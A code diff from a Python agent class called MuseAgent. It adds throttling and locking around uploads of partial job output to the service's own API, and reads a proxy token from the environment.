     def _safe_upload_all_outputs(self) -> None:
@@ -1582,8 +1754,14 @@ class MuseAgent:
         try:
             with self._job_lock:
                 job = dict(self.active_job) if self.active_job else None
-            if not job or job.get("output_uploaded"):
-                return
+        finally:
+            self._lifecycle_lock.release()
+        if not job or job.get("output_uploaded"):
+            return
+        now = time.monotonic()
+        if self._last_partial_sync_t > 0.0 and (now - self._last_partial_sync_t) < 45.0:
+            return
+        try:
             out_dir = job.get("output_dir") or ""
             sig = tuple(
                 os.path.getsize(os.path.join(out_dir, fn)) if os.path.isfile(os.path.join(out_dir, fn)) else 0
@@ -1591,24 +1769,24 @@ class MuseAgent:
             )
             if not any(sig) or sig == tuple(job.get("_last_partial_sig") or ()):
                 return
-            zbytes = self._build_output_zip_bytes(out_dir)
-            with self._job_lock:
-                if not self.active_job or self.active_job.get("job_id") != job.get("job_id") or self.active_job.get("output_uploaded"):
-                    return
-            self._http_request_raw(
-                "POST",
-                f"/api/v1/agent/output/{job['job_id']}?partial=1",
-                data=zbytes,
-                content_type="application/zip",
-                timeout=30.0,
-            )
-            with self._job_lock:
-                if self.active_job and self.active_job.get("job_id") == job.get("job_id"):
-                    self.active_job["_last_partial_sig"] = list(sig)
+            with self._archive_lock:
+                zbytes = self._build_output_zip_bytes(out_dir)
+                with self._job_lock:
+                    if not self.active_job or self.active_job.get("job_id") != job.get("job_id") or self.active_job.get("output_uploaded"):
+                        return
+                self._http_request_raw(
+                    "POST",
+                    f"/api/v1/agent/output/{job['job_id']}?partial=1",
+                    data=zbytes,
+                    content_type="application/zip",
+                    timeout=30.0,
+                )
+                self._last_partial_sync_t = time.monotonic()
+                with self._job_lock:
+                    if self.active_job and self.active_job.get("job_id") == job.get("job_id"):
+                        self.active_job["_last_partial_sig"] = list(sig)
         except Exception:
             pass
-        finally:
-            self._lifecycle_lock.release()
 
     def upload_finished_output_sync(self, force: bool = False) -> bool:
         if not force and not self._lifecycle_lock.acquire(blocking=False):
@@ -1743,6 +1921,7 @@ def main() -> None:
         env_file=os.environ.get("ENV_FILE", ""),
         pointer_url=os.environ.get("INDUK_POINTER_URL", ""),
         ufasproxy_url=os.environ.get("UFASPROXY_URL", ""),
+        ufasproxy_token=os.environ.get("UFASPROXY_TOKEN", ""),
     )
     asyncio.run(ag.run_forever())
 
